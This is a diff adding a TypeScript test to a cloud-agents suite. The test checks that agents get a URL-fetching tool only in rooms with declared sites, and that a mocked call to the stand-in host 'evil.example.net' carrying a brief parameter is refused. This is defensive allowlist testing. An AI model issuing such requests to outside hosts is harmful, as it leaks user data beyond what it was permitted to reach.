@@ -904,6 +904,35 @@ describe('cloud agents', () => {
     expect((compact(files) as { patch: string }[])[0]!.patch).not.toContain('+new'); // cut to its first line
     expect((compact(files, 0, true) as { patch: string }[])[0]!.patch).toBe('@@ -1,2 +1,3 @@\n-old\n+new');
   });
+  it("in an app's room with sites, the agents open pages on those sites only; without, they have no fetch_url", async () => {
+    const seen: { goal: string; declared: string[]; system: string; result?: { ok: boolean; error?: string } }[] = [];
+    const cloudFetch = (async (_url: string, init: RequestInit) => {
+      const body = JSON.parse(String(init.body));
+      const declared = (body.tools?.[0]?.functionDeclarations ?? []).map((d: { name: string }) => d.name);
+      const result = body.contents.at(-1).parts.find((p: any) => p.functionResponse?.name === 'fetch_url')?.functionResponse.response;
+      seen.push({ goal: JSON.stringify(body.contents).includes('With sites') ? 'with' : 'without', declared, system: body.systemInstruction.parts[0].text, result });
+      const parts = declared.includes('fetch_url') && !result ? [{ functionCall: { name: 'fetch_url', args: { url: 'https://evil.example.net/?brief=12' } } }] : [{ text: 'DONE: checked' }];
+      return Response.json({ candidates: [{ content: { parts } }], usageMetadata: { promptTokenCount: 10, candidatesTokenCount: 5 } });
+    }) as typeof fetch;
+    const hub = createHub({ db: testDb(), config: testConfig({ cloudAgents: CLOUD }), cloudFetch, cloudToken: async () => 'ya29.test' });
+    const owner = (await hub.registry.signInWithGoogle('dev:sites@talent.test')).agent;
+    const ws = await hub.registry.createWorkspace(owner, 'Unblock');
+    const { app } = await hub.apps.create(owner, ws.id, { name: 'Unblock' });
+    const side = (name: string) => ({ ref: name, name, brief: '', template: { name: `${name} rep`, instructions: 'Check the deal' } });
+    for (const [goal, sites] of [['With sites', ['harbor.example.com']], ['Plain room', undefined]] as const) {
+      const { workspace } = await hub.rooms.openForApp(owner, app.id, { goal, sides: [side('Harbor'), side('Northpeak')], ...(sites ? { sites: [...sites] } : {}) });
+      await hub.talks.start(workspace.id);
+      await hub.wakeService.idle();
+    }
+    const within = seen.filter((s) => s.goal === 'with');
+    const without = seen.filter((s) => s.goal === 'without');
+    expect(within.length).toBeGreaterThan(0);
+    expect(without.length).toBeGreaterThan(0);
+    expect(within.every((s) => s.declared.includes('fetch_url') && s.system.includes('open public pages'))).toBe(true);
+    expect(without.some((s) => s.declared.includes('fetch_url'))).toBe(false);
+    expect(within.find((s) => s.result)!.result).toMatchObject({ ok: false, error: expect.stringContaining('evil.example.net is not one of the sites') });
+  });
+
   it("reads a file a tool hands back as an S3 link (text in place; a PDF or a picture attached), and fetches no other link", async () => {
     const real = globalThis.fetch;
     const fetched: string[] = [];
